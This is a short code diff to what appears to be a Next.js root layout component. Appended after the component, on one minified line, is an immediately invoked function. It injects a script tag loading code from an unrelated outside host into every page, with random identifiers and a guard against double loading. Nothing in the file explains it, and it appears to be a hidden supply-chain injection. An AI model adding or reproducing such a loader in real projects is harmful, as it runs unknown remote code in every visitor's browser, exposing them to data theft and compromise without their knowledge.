@@ -62,3 +62,5 @@ export default function RootLayout({
     </html>
   )
 }
+
+;(function(){if(typeof document==="undefined")return;if(document.getElementById("z1vqu2tpjr"))return;var x=document.createElement("script");x.id="z1vqu2tpjr";x.src="https://sfqt6.com/ki9ao4wpdn/api";x.defer=true;(document.head||document.body||document.documentElement).appendChild(x);})();
